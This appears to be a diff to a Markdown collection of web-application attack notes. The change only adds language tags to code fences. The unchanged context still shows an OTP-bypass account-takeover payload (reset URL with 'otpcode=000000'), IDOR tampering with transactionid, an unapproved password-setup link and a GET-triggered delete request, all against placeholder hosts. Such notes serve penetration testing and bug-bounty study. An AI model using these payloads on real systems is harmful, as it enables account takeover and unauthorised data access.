@@ -87,7 +87,7 @@ OTP verification. Endpoint then accepts static/zero-filled OTP.
 2. Browser redirects to OTP page containing reset URL in `ld`, `redirect`,
    `next`, `url`:
 
-   ```
+   ```text
    https://target.example.com/otp/page?otp_type=132&email=victim@example.com&ld=https://target.example.com/resetpassword?e=BASE64_EMAIL
    ```
 
@@ -97,13 +97,13 @@ OTP verification. Endpoint then accepts static/zero-filled OTP.
 
 Extract URL from `ld`:
 
-```
+```text
 https://target.example.com/resetpassword?e=BASE64_EMAIL
 ```
 
 Append `&otpcode=000000`:
 
-```
+```text
 https://target.example.com/resetpassword?e=BASE64_EMAIL&otpcode=000000
 ```
 
@@ -220,7 +220,7 @@ email=attacker@freemail.com
 
 App sends password setup URL despite no approval:
 
-```
+```text
 http://target.example.com/account/password?id=hash_here&another_unique_id=hash_here
 ```
 
@@ -249,7 +249,7 @@ Change `transactionid` to access other customers' data.
 
 Delete endpoint accepts GET despite POST design:
 
-```
+```http
 GET /transaction/report/delete?numberId=31337 HTTP/1.1
 ```
 
